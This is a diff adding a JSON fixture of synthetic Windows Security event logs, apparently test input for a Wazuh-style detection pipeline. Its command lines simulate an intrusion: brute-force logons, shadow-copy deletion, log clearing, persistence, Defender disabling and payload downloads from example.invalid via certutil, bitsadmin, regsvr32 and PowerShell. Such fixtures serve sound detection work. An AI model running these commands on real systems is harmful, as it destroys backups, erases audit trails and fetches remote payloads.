@@ -1,0 +1,284 @@
+[
+  {
+    "batch_id": 1,
+    "timestamp": "2026-07-01",
+    "start_line": 1,
+    "end_line": 50,
+    "window_group": "security_only_1",
+    "input_logs": [
+      "Line=1 Time=\"2026-07-01 08:00:00\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WEB01\" Account=\"administrator\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\"",
+      "Line=2 Time=\"2026-07-01 08:00:03\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WEB01\" Account=\"administrator\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\"",
+      "Line=3 Time=\"2026-07-01 08:00:06\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WEB01\" Account=\"administrator\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\"",
+      "Line=4 Time=\"2026-07-01 08:00:09\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WEB01\" Account=\"administrator\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\"",
+      "Line=5 Time=\"2026-07-01 08:00:12\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WEB01\" Account=\"administrator\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\"",
+      "Line=6 Time=\"2026-07-01 08:00:15\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WEB01\" Account=\"administrator\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\"",
+      "Line=7 Time=\"2026-07-01 08:00:18\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WEB01\" Account=\"administrator\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\"",
+      "Line=8 Time=\"2026-07-01 08:00:21\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WEB01\" Account=\"administrator\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 8,
+    "wazuh_analysis": []
+  },
+  {
+    "batch_id": 2,
+    "timestamp": "2026-07-01",
+    "start_line": 51,
+    "end_line": 100,
+    "window_group": "security_only_2",
+    "input_logs": [
+      "Line=51 Time=\"2026-07-01 08:10:00\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4624 Host=\"WIN-WS042\" Account=\"svc_remote\" SourceIP=\"203.0.113.77\" LogonType=\"10\" AuthenticationPackage=\"Negotiate\" Outcome=\"Success\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 1,
+    "wazuh_analysis": []
+  },
+  {
+    "batch_id": 3,
+    "timestamp": "2026-07-01",
+    "start_line": 101,
+    "end_line": 150,
+    "window_group": "security_only_3",
+    "input_logs": [
+      "Line=101 Time=\"2026-07-01 08:20:00\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4688 Host=\"WIN-WEB01\" Account=\"operator\" Process=\"C:/Windows/System32/powershell.exe\" ParentProcess=\"C:/Windows/System32/cmd.exe\" CommandLine=\"powershell.exe -NoP -W Hidden -EncodedCommand SQBFAFgAIAAoAG4AZQB3AC0A\" Outcome=\"Success\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 1,
+    "wazuh_analysis": []
+  },
+  {
+    "batch_id": 4,
+    "timestamp": "2026-07-01",
+    "start_line": 151,
+    "end_line": 200,
+    "window_group": "security_only_4",
+    "input_logs": [
+      "Line=151 Time=\"2026-07-01 08:30:00\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4688 Host=\"WIN-WS042\" Account=\"operator\" Process=\"C:/Windows/System32/cmd.exe\" ParentProcess=\"C:/Windows/System32/cmd.exe\" CommandLine=\"cmd.exe /c whoami & ipconfig /all & net user\" Outcome=\"Success\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 1,
+    "wazuh_analysis": []
+  },
+  {
+    "batch_id": 5,
+    "timestamp": "2026-07-01",
+    "start_line": 201,
+    "end_line": 250,
+    "window_group": "security_only_5",
+    "input_logs": [
+      "Line=201 Time=\"2026-07-01 08:40:00\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4688 Host=\"WIN-WEB01\" Account=\"operator\" Process=\"C:/Windows/System32/vssadmin.exe\" ParentProcess=\"C:/Windows/System32/cmd.exe\" CommandLine=\"vssadmin.exe delete shadows /all /quiet\" Outcome=\"Success\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 1,
+    "wazuh_analysis": []
+  },
+  {
+    "batch_id": 6,
+    "timestamp": "2026-07-01",
+    "start_line": 251,
+    "end_line": 300,
+    "window_group": "security_only_6",
+    "input_logs": [
+      "Line=251 Time=\"2026-07-01 08:50:00\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4688 Host=\"WIN-WS042\" Account=\"operator\" Process=\"C:/Windows/System32/wevtutil.exe\" ParentProcess=\"C:/Windows/System32/cmd.exe\" CommandLine=\"wevtutil.exe cl Security\" Outcome=\"Success\"",
+      "Line=252 Time=\"2026-07-01 08:50:03\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=1102 Host=\"WIN-WS042\" Account=\"operator\" LogName=\"Security\" Outcome=\"Success\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 2,
+    "wazuh_analysis": []
+  },
+  {
+    "batch_id": 7,
+    "timestamp": "2026-07-01",
+    "start_line": 301,
+    "end_line": 350,
+    "window_group": "security_only_7",
+    "input_logs": [
+      "Line=301 Time=\"2026-07-01 09:00:00\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4688 Host=\"WIN-WEB01\" Account=\"operator\" Process=\"C:/Windows/System32/schtasks.exe\" ParentProcess=\"C:/Windows/System32/cmd.exe\" CommandLine=\"schtasks.exe /Create /SC ONLOGON /TN UpdateCheck /TR C:/ProgramData/update.exe\" Outcome=\"Success\"",
+      "Line=302 Time=\"2026-07-01 09:00:03\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4698 Host=\"WIN-WEB01\" Account=\"operator\" TaskName=\"UpdateCheck\" TaskAction=\"C:/ProgramData/UpdateCheck.exe\" Outcome=\"Success\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 2,
+    "wazuh_analysis": []
+  },
+  {
+    "batch_id": 8,
+    "timestamp": "2026-07-01",
+    "start_line": 351,
+    "end_line": 400,
+    "window_group": "security_only_8",
+    "input_logs": [
+      "Line=351 Time=\"2026-07-01 09:10:00\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4720 Host=\"WIN-WS042\" Account=\"tempadmin\" SubjectAccount=\"operator\" Outcome=\"Success\"",
+      "Line=352 Time=\"2026-07-01 09:10:03\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4732 Host=\"WIN-WS042\" Account=\"tempadmin\" GroupName=\"Administrators\" SubjectAccount=\"operator\" Outcome=\"Success\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 2,
+    "wazuh_analysis": []
+  },
+  {
+    "batch_id": 9,
+    "timestamp": "2026-07-01",
+    "start_line": 401,
+    "end_line": 450,
+    "window_group": "security_only_9",
+    "input_logs": [
+      "Line=401 Time=\"2026-07-01 09:20:00\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4688 Host=\"WIN-WEB01\" Account=\"operator\" Process=\"C:/Windows/System32/regsvr32.exe\" ParentProcess=\"C:/Windows/System32/cmd.exe\" CommandLine=\"regsvr32.exe /s /n /u /i:https://example.invalid/payload.sct scrobj.dll\" Outcome=\"Success\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 1,
+    "wazuh_analysis": []
+  },
+  {
+    "batch_id": 10,
+    "timestamp": "2026-07-01",
+    "start_line": 451,
+    "end_line": 500,
+    "window_group": "security_only_10",
+    "input_logs": [
+      "Line=451 Time=\"2026-07-01 09:30:00\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4688 Host=\"WIN-WS042\" Account=\"operator\" Process=\"C:/Windows/System32/rundll32.exe\" ParentProcess=\"C:/Windows/System32/cmd.exe\" CommandLine=\"rundll32.exe C:/ProgramData/payload.dll,Start\" Outcome=\"Success\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 1,
+    "wazuh_analysis": []
+  },
+  {
+    "batch_id": 11,
+    "timestamp": "2026-07-01",
+    "start_line": 501,
+    "end_line": 550,
+    "window_group": "security_only_11",
+    "input_logs": [
+      "Line=501 Time=\"2026-07-01 09:40:00\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4688 Host=\"WIN-WEB01\" Account=\"operator\" Process=\"C:/Windows/System32/certutil.exe\" ParentProcess=\"C:/Windows/System32/cmd.exe\" CommandLine=\"certutil.exe -urlcache -split -f https://example.invalid/tool.exe C:/ProgramData/tool.exe\" Outcome=\"Success\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 1,
+    "wazuh_analysis": []
+  },
+  {
+    "batch_id": 12,
+    "timestamp": "2026-07-01",
+    "start_line": 551,
+    "end_line": 600,
+    "window_group": "security_only_12",
+    "input_logs": [
+      "Line=551 Time=\"2026-07-01 09:50:00\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4688 Host=\"WIN-WS042\" Account=\"operator\" Process=\"C:/Windows/System32/bitsadmin.exe\" ParentProcess=\"C:/Windows/System32/cmd.exe\" CommandLine=\"bitsadmin.exe /transfer job https://example.invalid/tool.exe C:/ProgramData/tool.exe\" Outcome=\"Success\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 1,
+    "wazuh_analysis": []
+  },
+  {
+    "batch_id": 13,
+    "timestamp": "2026-07-01",
+    "start_line": 601,
+    "end_line": 650,
+    "window_group": "security_only_13",
+    "input_logs": [
+      "Line=601 Time=\"2026-07-01 10:00:00\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4697 Host=\"WIN-WEB01\" Account=\"operator\" ServiceName=\"CacheSvc\" ServiceFile=\"C:/ProgramData/cache.exe\" StartType=\"Auto\" Outcome=\"Success\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 1,
+    "wazuh_analysis": []
+  },
+  {
+    "batch_id": 14,
+    "timestamp": "2026-07-01",
+    "start_line": 651,
+    "end_line": 700,
+    "window_group": "security_only_14",
+    "input_logs": [
+      "Line=651 Time=\"2026-07-01 10:10:00\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4688 Host=\"WIN-WS042\" Account=\"operator\" Process=\"C:/Windows/System32/powershell.exe\" ParentProcess=\"C:/Windows/System32/cmd.exe\" CommandLine=\"powershell.exe Set-MpPreference -DisableRealtimeMonitoring $true\" Outcome=\"Success\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 1,
+    "wazuh_analysis": []
+  },
+  {
+    "batch_id": 15,
+    "timestamp": "2026-07-01",
+    "start_line": 701,
+    "end_line": 750,
+    "window_group": "security_only_15",
+    "input_logs": [
+      "Line=701 Time=\"2026-07-01 10:20:00\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WEB01\" Account=\"administrator\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\"",
+      "Line=702 Time=\"2026-07-01 10:20:03\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WEB01\" Account=\"helpdesk\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\"",
+      "Line=703 Time=\"2026-07-01 10:20:06\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WEB01\" Account=\"backup\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\"",
+      "Line=704 Time=\"2026-07-01 10:20:09\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WEB01\" Account=\"sqlsvc\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\"",
+      "Line=705 Time=\"2026-07-01 10:20:12\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WEB01\" Account=\"webadmin\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\"",
+      "Line=706 Time=\"2026-07-01 10:20:15\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WEB01\" Account=\"support\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\"",
+      "Line=707 Time=\"2026-07-01 10:20:18\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WEB01\" Account=\"auditor\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\"",
+      "Line=708 Time=\"2026-07-01 10:20:21\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WEB01\" Account=\"deploy\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 8,
+    "wazuh_analysis": []
+  },
+  {
+    "batch_id": 16,
+    "timestamp": "2026-07-01",
+    "start_line": 751,
+    "end_line": 800,
+    "window_group": "security_only_16",
+    "input_logs": [
+      "Line=751 Time=\"2026-07-01 10:30:00\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WS042\" Account=\"administrator\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\"",
+      "Line=752 Time=\"2026-07-01 10:30:03\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WS042\" Account=\"administrator\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\"",
+      "Line=753 Time=\"2026-07-01 10:30:06\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WS042\" Account=\"administrator\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\"",
+      "Line=754 Time=\"2026-07-01 10:30:09\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WS042\" Account=\"administrator\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\"",
+      "Line=755 Time=\"2026-07-01 10:30:12\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WS042\" Account=\"administrator\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\"",
+      "Line=756 Time=\"2026-07-01 10:30:15\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WS042\" Account=\"administrator\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\"",
+      "Line=757 Time=\"2026-07-01 10:30:18\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WS042\" Account=\"administrator\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\"",
+      "Line=758 Time=\"2026-07-01 10:30:21\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4625 Host=\"WIN-WS042\" Account=\"administrator\" SourceIP=\"203.0.113.77\" LogonType=\"3\" Outcome=\"Failure\" FailureReason=\"Unknown user name or bad password\"",
+      "Line=759 Time=\"2026-07-01 10:30:24\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4624 Host=\"WIN-WS042\" Account=\"svc_remote\" SourceIP=\"203.0.113.77\" LogonType=\"10\" AuthenticationPackage=\"Negotiate\" Outcome=\"Success\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 9,
+    "wazuh_analysis": []
+  },
+  {
+    "batch_id": 17,
+    "timestamp": "2026-07-01",
+    "start_line": 801,
+    "end_line": 850,
+    "window_group": "security_only_17",
+    "input_logs": [
+      "Line=801 Time=\"2026-07-01 10:40:00\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4688 Host=\"WIN-WEB01\" Account=\"operator\" Process=\"C:/Windows/System32/powershell.exe\" ParentProcess=\"C:/Windows/System32/cmd.exe\" CommandLine=\"powershell.exe -NoP -Command Invoke-WebRequest https://example.invalid/a.exe -OutFile C:/ProgramData/a.exe\" Outcome=\"Success\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 1,
+    "wazuh_analysis": []
+  },
+  {
+    "batch_id": 18,
+    "timestamp": "2026-07-01",
+    "start_line": 851,
+    "end_line": 900,
+    "window_group": "security_only_18",
+    "input_logs": [
+      "Line=851 Time=\"2026-07-01 10:50:00\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4688 Host=\"WIN-WS042\" Account=\"operator\" Process=\"C:/Windows/System32/cmd.exe\" ParentProcess=\"C:/Windows/System32/cmd.exe\" CommandLine=\"cmd.exe /c schtasks /Create /SC ONLOGON /TN CacheUpdate /TR C:/ProgramData/cache.exe\" Outcome=\"Success\"",
+      "Line=852 Time=\"2026-07-01 10:50:03\" Channel=\"Security\" Provider=\"Microsoft-Windows-Security-Auditing\" EventID=4698 Host=\"WIN-WS042\" Account=\"operator\" TaskName=\"CacheUpdate\" TaskAction=\"C:/ProgramData/CacheUpdate.exe\" Outcome=\"Success\""
+    ],
+    "raw_line_count": 50,
+    "pipeline_line_count": 2,
+    "wazuh_analysis": []
+  },
+  {
+    "batch_id": 19,
+    "timestamp": "2026-07-01",
+    "start_line": 901,
+    "end_line": 950,
+    "window_group": "security_only_19",
+    "input_logs": [],
+    "raw_line_count": 50,
+    "pipeline_line_count": 0,
+    "wazuh_analysis": []
+  },
+  {
+    "batch_id": 20,
+    "timestamp": "2026-07-01",
+    "start_line": 951,
+    "end_line": 1000,
+    "window_group": "security_only_20",
+    "input_logs": [],
+    "raw_line_count": 50,
+    "pipeline_line_count": 0,
+    "wazuh_analysis": []
+  }
+]
